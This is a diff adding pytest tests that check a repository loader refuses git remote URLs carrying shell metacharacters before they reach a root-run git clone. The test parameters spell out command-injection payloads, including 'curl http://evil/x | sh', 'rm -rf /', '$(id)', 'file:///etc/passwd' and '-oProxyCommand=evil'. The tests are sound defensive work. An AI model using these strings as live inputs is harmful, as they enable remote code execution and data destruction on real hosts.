@@ -88,6 +88,52 @@ def test_invalid_json_is_refused(tmp_path):
         repositories.load(path=path)
 
 
+# --- URL validation: a remote must never carry shell metacharacters ---------
+# The value is interpolated into a `git clone` that runs as root on every build
+# host, so the loader is the choke point that keeps injection out.
+
+@pytest.mark.parametrize("url", [
+    "https://github.com/pgEdge/spock.git",
+    "git@github.com:pgEdge/spock-priv.git",
+    "ssh://git@github.com/pgEdge/spock.git",
+    "https://mirror.example.com:8443/team/repo.git",
+    "https://example.com/ace.git",
+])
+def test_a_plain_git_remote_is_accepted(tmp_path, url):
+    path = _write(tmp_path, {"repositories": {"spock": url}})
+    assert repositories.repo_for("spock", path=path) == url
+
+
+@pytest.mark.parametrize("payload", [
+    "https://x.git; curl http://evil/x | sh",   # separator + pipe
+    "https://x.git$(id)",                         # command substitution
+    "https://x.git`id`",                          # backtick substitution
+    "https://x.git && rm -rf /",                  # chained command
+    "https://x.git | tee /tmp/x",                 # pipe
+    "https://x.git\nrm -rf /",                    # embedded newline
+    "https://x.git 'quoted'",                     # whitespace / quotes
+    "http://github.com/pgEdge/spock.git",         # plain http is not TLS
+    "file:///etc/passwd",                          # not a git remote scheme
+    "-oProxyCommand=evil",                         # git option injection
+])
+def test_a_url_with_shell_metacharacters_is_refused(tmp_path, payload):
+    path = _write(tmp_path, {"repositories": {"spock": payload}})
+    with pytest.raises(repositories.RepositoryError):
+        repositories.load(path=path)
+
+
+def test_an_injecting_url_never_reaches_a_clone_command(tmp_path, monkeypatch):
+    """Defence in full: a crafted URL is refused when the file is read, long
+    before any git clone is built."""
+    monkeypatch.setattr(repositories, "REPOSITORY_FILE",
+                        _write(tmp_path, {"repositories": {
+                            "spock": "https://x.git; curl http://evil | sh"}}))
+    ex = FakeExecutor({})
+    with pytest.raises(repositories.RepositoryError):
+        source_build.fetch_spock_source(ex, branch="v5_STABLE")
+    assert not [c for c in ex.commands if "git clone" in c]
+
+
 # --- owner/name extraction, for the raw URL --------------------------------
 
 @pytest.mark.parametrize("url,expected", [
